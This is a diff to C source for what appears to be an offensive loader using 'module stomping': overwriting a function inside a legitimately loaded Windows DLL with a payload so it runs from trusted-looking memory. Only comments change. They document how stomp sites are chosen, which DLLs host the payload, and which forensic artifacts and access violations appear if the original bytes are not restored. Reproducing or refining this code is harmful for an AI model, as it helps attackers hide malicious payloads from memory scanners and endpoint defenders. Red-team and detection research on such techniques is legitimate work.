@@ -130,9 +130,10 @@ static PVOID FindStompSite(PBYTE pBase, SIZE_T dwRequired)
 
 /* ModuleStomp_Alloc
  *
- * Loads the three DLLs identified by dll_indices and overwrites dwRequired
- * bytes at the site picked by FindStompSite() — normally one function inside
- * the host's .pdata, not a whole section.
+ * Iterates up to three DLLs identified by dll_indices, stopping at the first
+ * usable host, and overwrites dwRequired bytes at the site picked by
+ * FindStompSite() — normally one function inside the host's .pdata, not a
+ * whole section. Previously loaded hosts remain mapped.
  *
  * Original bytes are saved in an NtAllocateVirtualMemory'd buffer (*ppOriginalBytes) so
  * the caller can restore them after the payload is wiped.  Restoration:
@@ -141,11 +142,12 @@ static PVOID FindStompSite(PBYTE pBase, SIZE_T dwRequired)
  *   3. NtFreeVirtualMemory(*ppOriginalBytes, ...) - release save buffer
  *
  * Without restoration:
- *   - DEP violation: any code calling into the stomped DLL triggers an
- *     EXCEPTION_ACCESS_VIOLATION (ExceptionInformation[0] = 8) because the
- *     section has been left as PAGE_READWRITE (no execute bit).
- *   - Forensic artifact: a memory scanner sees a DLL's .text section full of
- *     zeros rather than valid code — an obvious anomaly.
+ *   - DEP violation: any code calling into the overwritten function or its
+ *     page-rounded span triggers EXCEPTION_ACCESS_VIOLATION
+ *     (ExceptionInformation[0] = 8) because that span is left PAGE_READWRITE
+ *     without an execute bit. The rest of .text is untouched.
+ *   - Forensic artifact: a memory scanner sees the overwritten span full of
+ *     zeros rather than valid code — an obvious local anomaly.
  */
 PVOID ModuleStomp_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
                         PVOID* ppOriginalBytes, SIZE_T* pOriginalBytesSz)
@@ -396,8 +398,9 @@ PVOID ModuleImage_Map(SIZE_T dwImageSize, const BYTE dll_indices[3], PVOID* ppVi
     for (int pass = 0; pass < 2; pass++) {
         int count = (pass == 0) ? 3 : 11;
         for (int step = 0; step < count; step++) {
-            /* Preset first; then largest-to-smallest (mshtml) so a big payload
-             * fits without mapping every pool member. */
+            /* Preset first; then indices 10..0 (starts with mshtml, the largest
+             * pool member) so a big payload can fit without mapping every member.
+             * This is index order, not strict size order. */
             BYTE idx = (pass == 0) ? dll_indices[step] : (BYTE)(10 - step);
             if (idx >= 11) continue;
 
